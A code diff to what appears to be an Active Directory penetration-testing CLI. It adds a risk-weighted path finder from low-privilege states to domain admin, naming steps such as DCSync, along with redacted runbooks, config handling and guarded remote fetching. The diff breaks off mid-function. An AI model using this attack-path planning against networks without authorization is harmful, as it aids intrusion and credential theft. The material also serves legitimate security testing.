+    return f"no ladder for {have!r}{hint}; known: {', '.join(sorted(known))}"
+
+
+@closes_connections
 def print_ladder(have: str, service: str | None = None, per_step: int = 2,
                  domain: str | None = None, dc: str | None = None,
-                 host: str | None = None, quiet: bool = False) -> tuple:
+                 host: str | None = None, quiet: bool = False,
+                 safe: bool = False) -> tuple:
+    validate_target(domain, dc, host)
     key = ladder_key(have)
     chain = NEXT_STEPS.get(key)
-    if not chain:
-        raise SystemExit(
-            f"no ladder for {have!r}; known: {', '.join(sorted(NEXT_STEPS))}"
-        )
+    if chain is None:
+        raise SystemExit(unknown_state_message(have, NEXT_STEPS))
     # the fallback ladder templates need no index, so search it only if we have it
     conn = connect() if DB.exists() else None
     dcs = split_targets(dc)
@@ -1144,6 +1674,9 @@ def print_ladder(have: str, service: str | None = None, per_step: int = 2,
     out.append("")
     steps = []
     for target, hint, recipes, example in chain:
+        risk = classify_risk(target, hint, [example])
+        if safe and not risk_allowed(risk, safe=True):
+            continue
         found = []
         for name in recipes:
             row = (conn.execute(
@@ -1158,7 +1691,7 @@ def print_ladder(have: str, service: str | None = None, per_step: int = 2,
         # prefer recipes written for the credential we hold, then the transport
         want = VARIANT_TOKENS.get(key, [])
 
-        def rank(item):
+        def rank(item, want=want):
             row, tech = item
             svcs = json.loads(row["meta"] or "{}").get("services", [])
             svc_rank = 0 if (not service or any(service.lower() in s.lower()
@@ -1211,20 +1744,309 @@ def print_ladder(have: str, service: str | None = None, per_step: int = 2,
             more += f" --service {svc_hint}"
         out.append(f"       more: {more}")
         out.append("")
+        # a recipe can raise the class above the fallback template's (DCSync)
+        risk = max(risk, classify_risk(target, hint, cmds), key=RISK_ORDER.get)
+        out.append(f"       risk: {risk}")
         steps.append({"target": target, "hint": hint, "commands": cmds,
-                      "recipes": recs, "more": more})
+                      "recipes": recs, "more": more, "risk": risk})
 
     text = "\n".join(out)
     if not quiet:
         print(text)
+    release(conn)
     return text, steps
+
+
+RUNBOOK_HEADER = ("# adkit runbook\n\nLadder steps and picked commands, "
+                  "newest last.\n")
+
+
+RISK_COST = {"read": 1, "credential": 2, "write": 5, "privilege": 8}
+
+
+def ladder_graph(domain: str | None = None, dc: str | None = None,
+                 host: str | None = None, safe: bool = False) -> dict:
+    """State -> {target: step}, built from the same printer the CLI uses."""
+    graph = {}
+    for state in NEXT_STEPS:
+        _text, steps = print_ladder(state, domain=domain, dc=dc, host=host,
+                                    quiet=True, safe=safe)
+        edges = {}
+        for step in steps:
+            # the ladder has parallel edges to Hash (DCSync and shadow creds)
+            edges.setdefault(ladder_key(step["target"]), []).append(step)
+        graph[state] = edges
+    return graph
+
+
+def find_path(graph: dict, start: str, goal: str,
+              avoid: set | None = None) -> tuple[list, int] | None:
+    """Dijkstra over ladder transitions, weighted by risk class."""
+    avoid = avoid or set()
+    if start == goal:
+        return [], 0
+    queue = [(0, 0, start, [])]
+    best = {start: 0}
+    serial = 0
+    while queue:
+        cost, _serial, state, steps = heapq.heappop(queue)
+        if state == goal:
+            return steps, cost
+        if cost > best.get(state, float("inf")):
+            continue
+        for target, options in graph.get(state, {}).items():
+            for step in options:
+                if step.get("risk") in avoid:
+                    continue
+                if target not in graph and target != goal:
+                    continue
+                new_cost = cost + RISK_COST.get(step.get("risk"), 1)
+                if new_cost >= best.get(target, float("inf")):
+                    continue
+                best[target] = new_cost
+                serial += 1
+                heapq.heappush(queue, (new_cost, serial, target,
+                                       steps + [{"from": state, "to": target, **step}]))
+    return None
+
+
+@closes_connections
+def cmd_path(args):
+    start = ladder_key(args.start)
+    goal = ladder_key(args.to)
+    known = set(NEXT_STEPS)
+    if start not in known:
+        raise SystemExit(unknown_state_message(args.start, known))
+    if goal not in known:
+        raise SystemExit(unknown_state_message(args.to, known))
+    avoid = {risk.lower() for risk in split_targets(args.avoid)}
+    unknown = avoid - set(RISK_COST)
+    if unknown:
+        raise SystemExit(f"unknown risk class(es): {', '.join(sorted(unknown))}")
+    graph = ladder_graph(args.domain, args.dc, args.host, safe=args.safe)
+    result = find_path(graph, start, goal, avoid)
+    if result is None:
+        raise SystemExit(f"no path {start} -> {goal}"
+                         + (f" avoiding {', '.join(sorted(avoid))}" if avoid else ""))
+    steps, cost = result
+    if args.json:
+        print(json.dumps({"schema_version": JSON_SCHEMA_VERSION,
+                          "from": start, "to": goal, "cost": cost,
+                          "avoid": sorted(avoid),
+                          "steps": steps}, indent=2))
+        return
+    print(f"path: {start} -> {goal}  (cost {cost})")
+    if avoid:
+        print(f"avoiding: {', '.join(sorted(avoid))}")
+    for number, step in enumerate(steps, 1):
+        print(f"\n  {number}. {step['from']} -> {step['to']}  "
+              f"[{step.get('risk', 'read')}]  {step['hint']}")
+        if args.commands:
+            for cmd in step["commands"]:
+                print(f"       $ {cmd}")
+        if step.get("recipes"):
+            print("       recipes: " + ", ".join(step["recipes"][:3]))
 
 
 def _ensure_runbook(path: Path) -> None:
     path.parent.mkdir(parents=True, exist_ok=True)
     if not path.exists():
-        path.write_text("# adkit runbook\n\nLadder steps and picked commands, "
-                        "newest last.\n")
+        fd = os.open(path, os.O_WRONLY | os.O_CREAT | os.O_EXCL, 0o600)
+        with os.fdopen(fd, "w") as handle:
+            handle.write(RUNBOOK_HEADER)
+    else:
+        # existing runbooks may predate private permissions
+        try:
+            os.chmod(path, 0o600)
+        except OSError:
+            pass
+
+
+def _write_private(path: Path, text: str) -> None:
+    path.parent.mkdir(parents=True, exist_ok=True)
+    fd, tmp = tempfile.mkstemp(prefix=path.name + ".", dir=str(path.parent))
+    try:
+        os.fchmod(fd, 0o600)
+        with os.fdopen(fd, "w") as handle:
+            handle.write(text)
+        os.replace(tmp, path)
+    except BaseException:
+        try:
+            os.unlink(tmp)
+        except OSError:
+            pass
+        raise
+
+
+def save_session(data: dict, directory: Path | None = None) -> Path:
+    directory = directory or SESSION_DIR
+    directory.mkdir(parents=True, exist_ok=True)
+    try:
+        os.chmod(directory, 0o700)
+    except OSError:
+        pass
+    data = {**data, "updated": datetime.now(timezone.utc).isoformat(timespec="seconds")}
+    path = directory / f"{data['id']}.json"
+    _write_private(path, json.dumps(data, indent=2))
+    return path
+
+
+def load_session(which: str = "last", directory: Path | None = None) -> dict:
+    directory = directory or SESSION_DIR
+    if which != "last":
+        candidate = Path(which).expanduser()
+        path = candidate if candidate.is_file() else directory / f"{which}.json"
+    else:
+        files = sorted(directory.glob("*.json"), key=lambda p: p.stat().st_mtime)
+        if not files:
+            raise SystemExit(f"no saved sessions in {directory}")
+        path = files[-1]
+    if not path.exists():
+        raise SystemExit(f"session not found: {which}")
+    try:
+        return json.loads(path.read_text())
+    except (OSError, ValueError) as exc:
+        raise SystemExit(f"cannot read session {path}: {exc}") from exc
+
+
+def list_sessions(directory: Path | None = None) -> list:
+    directory = directory or SESSION_DIR
+    return sorted(directory.glob("*.json"), key=lambda p: p.stat().st_mtime)
+
+
+def load_tags(path: Path | None = None) -> dict:
+    """Local entry tags: {casefolded name: [tag, ...]}, no telemetry."""
+    path = path or TAGS_FILE
+    if not path.exists():
+        return {}
+    try:
+        data = json.loads(path.read_text())
+    except (OSError, ValueError):
+        return {}
+    entries = data.get("entries") if isinstance(data, dict) else None
+    return entries if isinstance(entries, dict) else {}
+
+
+def save_tags(entries: dict, path: Path | None = None) -> Path:
+    path = path or TAGS_FILE
+    path.parent.mkdir(parents=True, exist_ok=True)
+    _write_private(path, json.dumps({"version": 1, "entries": entries},
+                                    indent=2, sort_keys=True))
+    return path
+
+
+def update_tags(name: str, add: list, remove: list, path: Path | None = None) -> list:
+    entries = load_tags(path)
+    key = name.strip().casefold()
+    current = [t for t in entries.get(key, []) if t not in remove]
+    for tag in add:
+        tag = tag.strip().lower()
+        if tag and tag not in current:
+            current.append(tag)
+    if current:
+        entries[key] = current
+    else:
+        entries.pop(key, None)
+    save_tags(entries, path)
+    return current
+
+
+@closes_connections
+def cmd_tag(args):
+    if args.action == "list":
+        entries = load_tags()
+        if args.json:
+            print(json.dumps({"schema_version": JSON_SCHEMA_VERSION,
+                              "entries": entries}, indent=2, sort_keys=True))
+            return
+        if not entries:
+            print("no tags yet: adkit tag add <entry> <tag>")
+        for name in sorted(entries):
+            print(f"{name}: {', '.join(sorted(entries[name]))}")
+        return
+    if not args.name:
+        raise SystemExit(f"tag {args.action} needs an entry name")
+    if not args.tags and args.action == "add":
+        raise SystemExit("tag add needs at least one tag")
+    tags = update_tags(args.name, args.tags if args.action == "add" else [],
+                       args.tags if args.action == "remove" else [])
+    if tags:
+        print(f"{args.name}: {', '.join(sorted(tags))}")
+    else:
+        print(f"{args.name}: no tags")
+
+
+def resolve_artifact_path(value: str, values: dict | None = None) -> str:
+    """Make a captured ccache/pfx path absolute when it exists on this host."""
+    path = Path(value).expanduser()
+    if path.exists():
+        return str(path.resolve())
+    for base in ((values or {}).get("artifact_dir"), Path.cwd()):
+        if base is None:
+            continue
+        candidate = Path(base) / value
+        if candidate.exists():
+            return str(candidate.resolve())
+    return value
+
+
+def choose_endpoint(endpoints: list, ports: tuple = (445, 88),
+                    timeout: float = 1.5) -> str | None:
+    """Pick the first reachable endpoint, falling back to the first listed."""
+    if not endpoints:
+        return None
+    for endpoint in endpoints:
+        for port in ports:
+            if port_open(endpoint, port, timeout):
+                return endpoint
+    return endpoints[0]
+
+
+def lock_backend() -> str:
+    """Which advisory-lock backend this host can use; `none` means unlocked."""
+    try:
+        import fcntl  # noqa: F401
+    except ImportError:
+        try:
+            import msvcrt  # noqa: F401
+        except ImportError:
+            return "none"
+        return "msvcrt"
+    return "fcntl"
+
+
+def _lock_exclusive(fd: int) -> None:
+    """Take an exclusive lock on `fd`, on POSIX or Windows."""
+    try:
+        import fcntl
+    except ImportError:
+        fcntl = None  # type: ignore[assignment]
+    if fcntl is not None:
+        try:
+            fcntl.flock(fd, fcntl.LOCK_EX)
+        except OSError:
+            pass
+        return
+    try:
+        import msvcrt
+    except ImportError:
+        return
+    try:
+        os.lseek(fd, 0, os.SEEK_SET)
+        msvcrt.locking(fd, msvcrt.LK_LOCK, 1)
+    except OSError:
+        pass
+
+
+def _append_private(path: Path, text: str) -> None:
+    """Append under an exclusive lock; create the file 0600."""
+    path.parent.mkdir(parents=True, exist_ok=True)
+    fd = os.open(path, os.O_WRONLY | os.O_CREAT | os.O_APPEND, 0o600)
+    try:
+        _lock_exclusive(fd)
+        os.write(fd, text.encode())
+    finally:
+        os.close(fd)
 
 
 def append_runbook(path: Path, have: str, service: str | None, steps: list,
@@ -1241,30 +2063,31 @@ def append_runbook(path: Path, have: str, service: str | None, steps: list,
             lines.append("  - recipes: " + ", ".join(f"`{r}`" for r in step["recipes"]))
         for cmd in step["commands"]:
             lines.append("  ```")
-            for chunk in cmd.splitlines():
+            for chunk in redact_command(cmd).splitlines():
                 lines.append("  " + chunk)
             lines.append("  ```")
         lines.append(f"  - next: `{step['more']}`")
-    with path.open("a") as handle:
-        handle.write("\n".join(lines) + "\n")
+    _append_private(path, "\n".join(lines) + "\n")
     print(f"runbook: appended to {path}", file=sys.stderr)
 
 
 def append_pick(path: Path, entry_name: str, source: str, kind: str,
-                command: str) -> None:
+                command: str, secrets: dict | None = None,
+                redact: bool = True) -> None:
     """Record a command yanked out of `pick` so the runbook reflects what was used."""
     path = path.expanduser()
     _ensure_runbook(path)
     head = f"\n## {datetime.now().strftime('%Y-%m-%d %H:%M')} \u2014 pick: `{entry_name}`"
     lines = [head, "", f"- [ ] **{kind}** \u2014 {source}", "  ```"]
-    for chunk in (command or "").rstrip().splitlines():
+    body = redact_command(command, secrets) if redact else (command or "")
+    for chunk in body.rstrip().splitlines():
         lines.append("  " + chunk)
     lines.append("  ```")
-    with path.open("a") as handle:
-        handle.write("\n".join(lines) + "\n")
+    _append_private(path, "\n".join(lines) + "\n")
     print(f"runbook: appended pick to {path}", file=sys.stderr)
 
 
+@closes_connections
 def cmd_ad(args):
     if args.save and not args.next:
         raise SystemExit("--save only makes sense with --next")
@@ -1273,20 +2096,29 @@ def cmd_ad(args):
             raise SystemExit(
                 "--next needs --have (no_creds, username, password, hash, tgt, tgs, shell, pfx)"
             )
-        _text, steps = print_ladder(args.have, args.service,
-                                    domain=args.domain, dc=args.dc, host=args.host)
+        text, steps = print_ladder(args.have, args.service,
+                                   domain=args.domain, dc=args.dc, host=args.host,
+                                   safe=args.safe, quiet=args.json)
+        if args.json:
+            print(json.dumps({
+                "schema_version": JSON_SCHEMA_VERSION,
+                "have": ladder_key(args.have),
+                "domain": args.domain, "dc": args.dc, "host": args.host,
+                "steps": steps,
+            }, indent=2))
+            return
         if args.save:
             target = "  ".join(filter(None, [f"domain={args.domain}" if args.domain else "",
                                               f"dc={args.dc}" if args.dc else "",
                                               f"host={args.host}" if args.host else ""])) or None
             append_runbook(Path(args.runbook) if args.runbook
-                           else BASE / "data" / "runbook.md",
+                           else RUNBOOK,
                            args.have, args.service, steps, target=target)
         return
 
-    args.source = "wadcoms"
+    args.source = ["wadcoms"]
     conn = connect()
-    rows = [r for r in fetch(conn, args.query) if matches(conn, r, args)]
+    rows = query_rows(conn, args)
     print(f"{len(rows)} AD technique(s)"
           + (f" for have={args.have}" if args.have else "") + "\n")
     for row in rows[: args.limit]:
@@ -1295,6 +2127,253 @@ def cmd_ad(args):
         print(f"\u2026 {len(rows) - args.limit} more — raise --limit")
     if args.have:
         print(f"next: adkit.py ad --have {args.have} --next")
+
+
+JSON_SCHEMA_VERSION = 1
+CONFIG_KEYS = ("domain", "dc", "host", "user", "service", "runbook")
+
+
+def config_path(explicit: str | None = None) -> Path:
+    if explicit:
+        return Path(explicit).expanduser()
+    override = os.environ.get("ADKIT_CONFIG")
+    if override:
+        return Path(override).expanduser()
+    base = os.environ.get("XDG_CONFIG_HOME") or os.path.join(Path.home(), ".config")
+    return Path(base) / "adkit" / "config.yml"
+
+
+def load_config(explicit: str | None = None) -> dict:
+    path = config_path(explicit)
+    if not path.exists():
+        return {}
+    try:
+        data = yaml.safe_load(path.read_text()) or {}
+    except (OSError, yaml.YAMLError) as exc:
+        raise SystemExit(f"cannot read config {path}: {exc}") from exc
+    return data if isinstance(data, dict) else {}
+
+
+def write_config(data: dict, explicit: str | None = None) -> Path:
+    path = config_path(explicit)
+    path.parent.mkdir(parents=True, exist_ok=True)
+    fd = os.open(path, os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
+    with os.fdopen(fd, "w") as handle:
+        yaml.safe_dump(data, handle, sort_keys=True)
+    try:
+        os.chmod(path, 0o600)
+    except OSError:
+        pass
+    return path
+
+
+def config_values(cfg: dict, profile: str | None) -> dict:
+    merged = {}
+    default = cfg.get("default")
+    if isinstance(default, dict):
+        merged.update(default)
+    for key in CONFIG_KEYS:
+        if key in cfg:
+            merged.setdefault(key, cfg[key])
+    profiles = cfg.get("profiles")
+    if profile and isinstance(profiles, dict) and isinstance(profiles.get(profile), dict):
+        merged.update(profiles[profile])
+    return merged
+
+
+def apply_config(args) -> None:
+    """CLI flag > environment > profile > default, for commands that accept them."""
+    cfg = load_config(getattr(args, "config", None))
+    profile = getattr(args, "profile", None) or os.environ.get("ADKIT_PROFILE") \
+        or cfg.get("profile")
+    values = config_values(cfg, profile)
+    for key in CONFIG_KEYS:
+        if not hasattr(args, key) or getattr(args, key):
+            continue
+        env = os.environ.get("ADKIT_" + key.upper())
+        if env:
+            setattr(args, key, env)
+        elif values.get(key):
+            setattr(args, key, values[key])
+
+
+@closes_connections
+def cmd_config(args):
+    data = load_config(args.config)
+    if args.action == "path":
+        print(config_path(args.config))
+        return
+    if args.action == "list":
+        print(yaml.safe_dump(data, sort_keys=True), end="")
+        return
+    if args.action == "get":
+        value = data
+        for part in (args.key or "").split("."):
+            if not isinstance(value, dict) or part not in value:
+                raise SystemExit(f"config key not set: {args.key}")
+            value = value[part]
+        if isinstance(value, (dict, list)):
+            print(yaml.safe_dump(value, sort_keys=True), end="")
+        else:
+            print(value)
+        return
+
+    parts = (args.key or "").split(".")
+    if not args.key:
+        raise SystemExit("config set/unset needs a key")
+    if args.action == "set" and args.value is None:
+        raise SystemExit("config set needs a value")
+    if args.action == "set":
+        cursor = data
+        for part in parts[:-1]:
+            cursor = cursor.setdefault(part, {})
+            if not isinstance(cursor, dict):
+                raise SystemExit(f"config key is not a table: {args.key}")
+        cursor[parts[-1]] = args.value
+    elif args.action == "unset":
+        cursor = data
+        for part in parts[:-1]:
+            cursor = cursor.get(part)
+            if not isinstance(cursor, dict):
+                raise SystemExit(f"config key not set: {args.key}")
+        cursor.pop(parts[-1], None)
+    path = write_config(data, args.config)
+    print(f"wrote {path}")
+
+COMMANDS = ("build", "search", "pick", "show", "ad", "path", "doctor",
+            "validate", "session", "web", "widget", "facets", "stats",
+            "tag", "export", "report", "completion", "config")
+LADDER_STATES = ("no_creds", "username", "password", "hash", "tgt", "tgs",
+                 "shell", "pfx", "service_account", "adcs", "acl",
+                 "delegation", "local_admin", "trust", "domain_admin")
+SOURCES = tuple(sorted(REPOS))
+
+BASH_COMPLETION = r'''# bash completion for adkit
+_adkit() {
+  local cur prev
+  COMPREPLY=()
+  cur="${COMP_WORDS[COMP_CWORD]}"
+  prev="${COMP_WORDS[COMP_CWORD-1]}"
+  local cmds="__COMMANDS__"
+  local states="__STATES__"
+  local sources="__SOURCES__"
+  case "$prev" in
+    --have) COMPREPLY=( $(compgen -W "$states" -- "$cur") ); return ;;
+    -s|--source) COMPREPLY=( $(compgen -W "$sources" -- "$cur") ); return ;;
+    --runbook|--out) COMPREPLY=( $(compgen -f -- "$cur") ); return ;;
+  esac
+  if [[ $COMP_CWORD -eq 1 ]]; then
+    COMPREPLY=( $(compgen -W "$cmds" -- "$cur") )
+  fi
+}
+complete -F _adkit adkit adkit.py
+'''
+
+ZSH_COMPLETION = r'''#compdef adkit
+_adkit() {
+  local -a cmds states sources
+  cmds=(__COMMANDS__)
+  states=(__STATES__)
+  sources=(__SOURCES__)
+  _arguments -s \
+    '1:command:($cmds)' \
+    '--have[what you hold]:state:($states)' \
+    '(-s --source)'{-s,--source}'[limit to one project]:source:($sources)' \
+    '*:argument:_files'
+}
+compdef _adkit adkit
+'''
+
+FISH_COMPLETION = r'''# fish completion for adkit
+complete -c adkit -f
+complete -c adkit -n "__fish_use_subcommand" -a "__COMMANDS__"
+complete -c adkit -l have -x -a "__STATES__"
+complete -c adkit -s s -l source -x -a "__SOURCES__"
+'''
+
+
+def completion_script(shell: str) -> str:
+    data = {"__COMMANDS__": " ".join(COMMANDS),
+            "__STATES__": " ".join(LADDER_STATES),
+            "__SOURCES__": " ".join(SOURCES)}
+    template = {"bash": BASH_COMPLETION, "zsh": ZSH_COMPLETION,
+                "fish": FISH_COMPLETION}[shell]
+    for key, value in data.items():
+        template = template.replace(key, value)
+    return template
+
+
+def cmd_completion(args):
+    print(completion_script(args.shell), end="")
+
+
+def load_runbook_text(path: str | None) -> str:
+    path = Path(path).expanduser() if path else RUNBOOK
+    if not path.exists():
+        return ""
+    return path.read_text(errors="replace")
+
+
+def parse_runbook_sections(text: str) -> list:
+    sections = []
+    current = None
+    for line in (text or "").splitlines():
+        if line.startswith("## "):
+            current = {"title": line[3:].strip(), "lines": []}
+            sections.append(current)
+        elif current is not None:
+            current["lines"].append(line)
+    return sections
+
+
+def build_report(runbook: str | None = None, session: str | None = None,
+                 title: str = "adkit engagement report") -> dict:
+    raw = load_runbook_text(runbook)
+    redacted = "\n".join(redact_command(line) for line in raw.splitlines())
+    data = {"schema_version": JSON_SCHEMA_VERSION, "title": title,
+            "generated": datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M UTC"),
+            "runbook": str(Path(runbook).expanduser() if runbook else RUNBOOK),
+            "content": redacted,
+            "sections": parse_runbook_sections(redacted)}
+    if session:
+        checkpoint = load_session(session)
+        checkpoint = dict(checkpoint)
+        checkpoint["values"] = {
+            key: (REDACTED if key in ("password", "hash") and value else value)
+            for key, value in (checkpoint.get("values") or {}).items()
+        }
+        checkpoint["artifacts"] = {
+            key: (REDACTED if key == "hash" and value else value)
+            for key, value in (checkpoint.get("artifacts") or {}).items()
+        }
+        data["session"] = checkpoint
+    return data
+
+
+@closes_connections
+def cmd_report(args):
+    report = build_report(args.runbook, args.session, args.title)
+    if args.format == "json":
+        body = json.dumps(report, indent=2)
+    elif args.format == "html":
+        body = ("<!doctype html><meta charset=\"utf-8\">\n"
+                f"<title>{html.escape(report['title'])}</title>\n"
+                "<style>body{font:14px/1.5 system-ui,sans-serif;max-width:1000px;"
+                "margin:32px auto;padding:0 16px}pre{background:#f4f4f4;padding:16px;"
+                "overflow:auto;white-space:pre-wrap}</style>\n"
+                f"<h1>{html.escape(report['title'])}</h1>\n"
+                f"<p class=\"meta\">Generated {html.escape(report['generated'])}</p>\n"
+                f"<pre>{html.escape(report['content'])}</pre>\n")
+    else:
+        body = (f"# {report['title']}\n\n"
+                f"Generated {report['generated']}\n\n"
+                f"{report['content']}\n")
+    if args.out:
+        path = Path(args.out).expanduser()
+        _write_private(path, body)
+        print(f"wrote {args.format} report to {path}")
+    else:
+        print(body, end="" if body.endswith("\n") else "\n")
 
 
 WIDGET_ZSH = """adkit-yank() {
@@ -1316,6 +2395,15 @@ WIDGET_BASH = """_adkit_yank() {
 bind -x '"\\C-g":_adkit_yank'
 """
 
+WIDGET_POWERSHELL = r'''function global:adkit-yank {
+  $cmd = & '{{PY}}' '{{SCRIPT}}' pick
+  if ($LASTEXITCODE -eq 0 -and $cmd) {
+    [Microsoft.PowerShell.PSConsoleReadLine]::Insert($cmd)
+  }
+}
+Set-PSReadLineKeyHandler -Chord 'Ctrl+g' -ScriptBlock { adkit-yank }
+'''
+
 
 def pkinit_status() -> list[str]:
     """Where the PKINIT scripts the pfx ladder steps call actually live."""
@@ -1327,14 +2415,347 @@ def pkinit_status() -> list[str]:
     return out
 
 
+def selfcheck_rows(args) -> list[dict]:
+    """What this install can actually do here, one verified line per capability."""
+    rows: list[dict] = []
+
+    def add(name: str, status: str, detail: str) -> None:
+        rows.append({"name": name, "status": status, "detail": detail})
+
+    py_ok = sys.version_info >= (3, 10)
+    add("python", "PASS" if py_ok else "FAIL", platform.python_version())
+    probe = sqlite3.connect(":memory:")
+    try:
+        probe.execute("CREATE VIRTUAL TABLE t USING fts5(x)")
+        add("sqlite-fts5", "PASS", sqlite3.sqlite_version)
+    except sqlite3.Error as exc:
+        add("sqlite-fts5", "FAIL", f"FTS5 unavailable: {exc}")
+    finally:
+        probe.close()
+    try:
+        import yaml
+        add("yaml", "PASS", getattr(yaml, "__version__", "present"))
+    except ImportError:
+        add("yaml", "WARN",
+            "missing; read-only commands still work, build and plugins do not")
+    if DB.exists():
+        try:
+            conn = sqlite3.connect(DB)
+            try:
+                count = conn.execute("SELECT COUNT(*) FROM entries").fetchone()[0]
+            finally:
+                conn.close()
+            add("index", "PASS", f"{count} entries at {DB}")
+        except sqlite3.Error as exc:
+            add("index", "FAIL", f"{DB}: {exc}")
+    else:
+        add("index", "WARN", f"missing at {DB}; run: adkit build")
+    try:
+        cfg = load_config(getattr(args, "config", None))
+        add("config", "PASS",
+            f"{config_path(getattr(args, 'config', None))} ({len(cfg)} key(s))")
+    except SystemExit as exc:
+        add("config", "FAIL", str(exc))
+    home = data_home()
+    if home.exists():
+        add("data-home", "PASS" if os.access(home, os.W_OK) else "FAIL", str(home))
+    else:
+        add("data-home", "WARN", f"{home} (created on first build)")
+    if os.name == "nt":
+        add("permissions", "WARN", "0600/0700 are not enforced on Windows; ACLs apply")
+    else:
+        add("permissions", "PASS", "private files use 0600/0700")
+    backend = lock_backend()
+    add("lock", "PASS" if backend != "none" else "WARN",
+        backend if backend != "none"
+        else "no advisory lock; concurrent appends can interleave")
+    finder = fzf_binary()
+    add("fzf", "PASS" if finder else "WARN",
+        finder or "not found; pick and Ctrl-G are disabled")
+    clip = clipboard_command()
+    add("clipboard", "PASS" if clip else "WARN",
+        " ".join(clip) if clip else "no clipboard helper; yank is disabled")
+    shell = (os.environ.get("COMSPEC", "cmd.exe") if os.name == "nt"
+             else os.environ.get("SHELL", "/bin/sh"))
+    add("shell", "PASS", shell)
+    add("platform", "PASS", f"{sys.platform} ({platform.machine()})")
+    return rows
+
+
+def cmd_selfcheck(args):
+    """Prove a clean install here: hard requirements fail, helpers only warn."""
+    rows = selfcheck_rows(args)
+    failures = sum(1 for row in rows if row["status"] == "FAIL")
+    warnings = sum(1 for row in rows if row["status"] == "WARN")
+    if args.json:
+        print(json.dumps({"schema_version": JSON_SCHEMA_VERSION,
+                          "version": __version__, "ok": failures == 0,
+                          "failures": failures, "warnings": warnings,
+                          "checks": rows}, indent=2))
+    else:
+        print(f"adkit {__version__} selfcheck \u2014 {sys.platform} "
+              f"({platform.machine()}), Python {platform.python_version()}\n")
+        for row in rows:
+            print(f"{row['status']:<5} {row['name']:<12} {row['detail']}")
+        print(f"\n{failures} failed, {warnings} warning(s)")
+    if failures:
+        raise SystemExit(1)
+
+
+# --------------------------------------------------------------------------- remote intake
+
+
+class FetchError(Exception):
+    """A remote fetch failed in a way the operator should see without a traceback."""
+
+
+CLOUD_SCHEMES = ("s3", "gs", "az")
+
+
+def redact_uri(uri: str) -> str:
+    """Drop credentials and query strings, which is where signed URLs keep secrets."""
+    parsed = urlparse(uri)
+    if not parsed.scheme or not parsed.netloc:
+        return uri
+    netloc = parsed.netloc.rsplit("@", 1)[-1]
+    path = parsed.path or ""
+    if parsed.query:
+        path += "?<redacted>"
+    return f"{parsed.scheme}://{netloc}{path}"
+
+
+def cloud_url(uri: str) -> str:
+    """Map s3://, gs:// and az:// object URIs to their HTTPS endpoint."""
+    parsed = urlparse(uri)
+    scheme = parsed.scheme.lower()
+    rest = parsed.path.lstrip("/")
+    if scheme == "s3":
+        url = f"https://{parsed.netloc}.s3.amazonaws.com/{rest}"
+    elif scheme == "gs":
+        url = f"https://storage.googleapis.com/{parsed.netloc}/{rest}"
+    elif scheme == "az":
+        container, _, blob = rest.partition("/")
+        if not container or not blob:
+            raise FetchError("az:// wants az://account/container/blob")
+        url = f"https://{parsed.netloc}.blob.core.windows.net/{container}/{blob}"
+    else:
+        raise FetchError(f"unsupported cloud scheme: {scheme}")
+    if parsed.query:
+        url += "?" + parsed.query
+    return url
+
+
+def parse_ssh_target(target: str) -> tuple[str, str]:
+    """Split `user@host:/path` without ever letting the path reach a shell unquoted."""
+    host, separator, path = target.rpartition(":")
+    if not separator or not host or not path:
+        raise FetchError("ssh target must look like user@host:/path")
+    return host, path
+
+
+def build_headers(raw, token_env: str | None) -> dict:
+    headers = {}
+    for item in raw or []:
+        name, separator, value = item.partition(":")
+        name, value = name.strip(), value.strip()
+        if not separator or not name or not value:
+            raise SystemExit(f"--header wants 'Name: value', got {item!r}")
+        if "\r" in name + value or "\n" in name + value:
+            raise SystemExit("--header must not contain CR or LF")
+        headers[name] = value
+    if token_env:
+        token = os.environ.get(token_env)
+        if not token:
+            raise SystemExit(f"--token-env {token_env} is not set")
+        headers["Authorization"] = f"Bearer {token}"
+    return headers
+
+
+def fetch_http(url: str, headers: dict, timeout: float, max_bytes: int,
+               insecure: bool, allow_http: bool):
+    # fetch_one() already restricts the scheme; keep the guard next to urlopen so
+    # file:/ and friends can never be reached even if this is called directly.
+    if urlparse(url).scheme.lower() not in ("http", "https"):
+        raise FetchError("only http and https URLs are fetched")
+    request = urllib.request.Request(url, headers=headers, method="GET")
+    context = ssl.create_default_context()
+    if insecure:
+        context.check_hostname = False
+        context.verify_mode = ssl.CERT_NONE
+        print("[fetch] warning: TLS verification disabled by --insecure", file=sys.stderr)
+    # The scheme is restricted above, and the final URL is re-checked below.
+    with urllib.request.urlopen(  # nosec B310
+            request, timeout=timeout, context=context) as response:
+        final_scheme = urlparse(response.geturl()).scheme.lower()
+        if final_scheme == "http" and not allow_http:
+            raise FetchError("redirected to plain http; refusing without --allow-http")
+        declared = response.headers.get("Content-Length")
+        if declared and declared.isdigit() and int(declared) > max_bytes:
+            raise FetchError(f"object is larger than --max-bytes ({max_bytes})")
+        chunks, total = [], 0
+        while True:
+            chunk = response.read(65536)
+            if not chunk:
+                break
+            total += len(chunk)
+            if total > max_bytes:
+                raise FetchError(f"object is larger than --max-bytes ({max_bytes})")
+            chunks.append(chunk)
+        return (b"".join(chunks), response.headers.get("Content-Type", ""),
+                response.status)
+
+
+def fetch_ssh(target: str, timeout: float, max_bytes: int, trust_host: bool):
+    """Read one file over OpenSSH in batch mode, with host keys checked by default."""
+    host, path = parse_ssh_target(target)
+    ssh = shutil.which("ssh")
+    if not ssh:
+        raise FetchError("ssh is not on PATH")
+    policy = "accept-new" if trust_host else "yes"
+    command = [ssh, "-o", "BatchMode=yes",
+               "-o", f"ConnectTimeout={max(1, int(timeout))}",
+               "-o", f"StrictHostKeyChecking={policy}",
+               "--", host, "cat", "--", shlex.quote(path)]
+    try:
+        proc = subprocess.run(command, capture_output=True, timeout=timeout)
+    except subprocess.TimeoutExpired:
+        raise FetchError(f"ssh timed out after {timeout:g}s") from None
+    if proc.returncode != 0:
+        lines = proc.stderr.decode(errors="replace").strip().splitlines()
+        raise FetchError(f"ssh failed ({proc.returncode}): "
+                         f"{lines[-1] if lines else 'no output'}")
+    if len(proc.stdout) > max_bytes:
+        raise FetchError(f"object is larger than --max-bytes ({max_bytes})")
+    return proc.stdout, "application/octet-stream", 0
+
+
+def fetch_one(target: str, args, headers: dict):
+    """Dispatch one target; returns (bytes, content type, status, transport)."""
+    scheme = urlparse(target).scheme.lower()
+    if scheme in CLOUD_SCHEMES:
+        target = cloud_url(target)
+        scheme = "https"
+    if scheme in ("http", "https"):
+        if scheme == "http" and not args.allow_http:
+            raise FetchError("refusing plain http; pass --allow-http for an isolated lab")
+        data, content_type, code = fetch_http(
